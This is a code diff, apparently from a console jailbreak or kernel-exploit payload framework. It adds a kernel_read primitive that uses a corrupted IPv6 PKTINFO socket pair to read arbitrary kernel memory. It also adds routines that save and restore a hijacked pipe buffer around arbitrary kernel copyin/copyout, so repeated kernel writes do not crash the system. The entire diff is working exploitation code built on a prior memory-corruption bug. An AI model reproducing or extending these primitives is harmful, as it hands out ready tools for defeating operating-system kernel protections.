@@ -27,6 +27,8 @@ along with this program; see the file COPYING. If not, see
 #define IPPROTO_IPV6 41
 #define IPV6_PKTINFO 46
 
+#define SYS_getsockopt 118
+
 #define ESRCH 3
 #define EBADF 9
 #define EFAULT 14
@@ -112,6 +114,17 @@ static int rw_pair[2] = {-1, -1};
 
 #define MASTER_SOCK rw_pair[0]
 #define VICTIM_SOCK rw_pair[1]
+
+/**
+ * The pipe's own buffer, as the kernel allocated it. Every copy points the
+ * pipe at another kernel address, so it is put back afterwards; the kernel
+ * frees whatever the pipe points at when the process goes away.
+ **/
+static unsigned int pipe_idle_size = 0;
+static unsigned long pipe_idle_buffer = 0;
+
+static void kernel_pipe_save(void);
+static void kernel_pipe_restore(void);
 
 static int kernel_is_heap_addr(unsigned long kaddr) {
   unsigned int hi;
@@ -241,6 +254,7 @@ int __kernel_init(payload_args_t *args) {
   if (!(pipe_addr = args->kpipe_addr)) {
     return -EFAULT;
   }
+  kernel_pipe_save();
   if (!(KERNEL_ADDRESS_DATA_BASE = args->kdata_base_addr)) {
     return -EFAULT;
   }
@@ -299,8 +313,73 @@ static int kernel_write(unsigned long kaddr, void *data, unsigned long len) {
   return 0;
 }
 
+/**
+ * Read one pktinfo worth of kernel memory through the socket pair alone.
+ **/
+static int kernel_read(unsigned long kaddr, kernel_pipebuf_t *data) {
+  kernel_pipebuf_t buf = {0};
+  unsigned int len = sizeof(*data);
+
+  if (!(kaddr & 0xffff000000000000)) {
+    return -1;
+  }
+
+  buf.vbuf.kaddr = kaddr;
+
+  if (ps_syscall(SYS_setsockopt, MASTER_SOCK, IPPROTO_IPV6, IPV6_PKTINFO, &buf,
+                 sizeof(buf))) {
+    return -1;
+  }
+
+  if (ps_syscall(SYS_getsockopt, VICTIM_SOCK, IPPROTO_IPV6, IPV6_PKTINFO, data,
+                 &len)) {
+    return -1;
+  }
+
+  return len == sizeof(*data) ? 0 : -1;
+}
+
+static void kernel_pipe_save(void) {
+  kernel_pipebuf_t head = {0};
+  kernel_pipebuf_t tail = {0};
+
+  pipe_idle_size = 0;
+  pipe_idle_buffer = 0;
+
+  if (kernel_read(pipe_addr, &head) || kernel_read(pipe_addr + 12, &tail)) {
+    return;
+  }
+
+  if (head.flags.cnt || !tail.pbuf.size || tail.pbuf.size > 0x100000 ||
+      (tail.pbuf.size & 0xfff) || (tail.pbuf.kaddr >> 48) != 0xffff) {
+    return;
+  }
+
+  pipe_idle_size = tail.pbuf.size;
+  pipe_idle_buffer = tail.pbuf.kaddr;
+}
+
+static void kernel_pipe_restore(void) {
+  kernel_pipebuf_t buf = {0};
+
+  if (!pipe_idle_buffer) {
+    return;
+  }
+
+  buf.flags.reserved = pipe_idle_size;
+  if (kernel_write(pipe_addr, &buf, sizeof(buf))) {
+    return;
+  }
+
+  buf.pbuf.size = pipe_idle_size;
+  buf.pbuf.kaddr = pipe_idle_buffer;
+  buf.pbuf.reserved = 0;
+  kernel_write(pipe_addr + 12, &buf, sizeof(buf));
+}
+
 int kernel_copyin(const void *uaddr, unsigned long kaddr, unsigned long len) {
   kernel_pipebuf_t buf = {0};
+  int ret = 0;
 
   if (!kaddr || !uaddr || !len) {
     SET_ERRNO(EINVAL);
@@ -317,19 +396,19 @@ int kernel_copyin(const void *uaddr, unsigned long kaddr, unsigned long len) {
   buf.pbuf.kaddr = kaddr;
   buf.pbuf.reserved = 0;
 
-  if (kernel_write(pipe_addr + 12, &buf, sizeof(buf))) {
-    return -1;
+  if (kernel_write(pipe_addr + 12, &buf, sizeof(buf)) ||
+      ps_syscall(SYS_write, rw_pipe[1], uaddr, len) < 0) {
+    ret = -1;
   }
 
-  if (ps_syscall(SYS_write, rw_pipe[1], uaddr, len) < 0) {
-    return -1;
-  }
+  kernel_pipe_restore();
 
-  return 0;
+  return ret;
 }
 
 int kernel_copyout(unsigned long kaddr, void *uaddr, unsigned long len) {
   kernel_pipebuf_t buf = {0};
+  int ret = 0;
 
   if (!kaddr || !uaddr || !len) {
     SET_ERRNO(EINVAL);
@@ -347,15 +426,14 @@ int kernel_copyout(unsigned long kaddr, void *uaddr, unsigned long len) {
   buf.pbuf.kaddr = kaddr;
   buf.pbuf.reserved = 0;
 
-  if (kernel_write(pipe_addr + 12, &buf, sizeof(buf))) {
-    return -1;
+  if (kernel_write(pipe_addr + 12, &buf, sizeof(buf)) ||
+      ps_syscall(SYS_read, rw_pipe[0], uaddr, len) < 0) {
+    ret = -1;
   }
 
-  if (ps_syscall(SYS_read, rw_pipe[0], uaddr, len) < 0) {
-    return -1;
-  }
+  kernel_pipe_restore();
 
-  return 0;
+  return ret;
 }
 
 /**
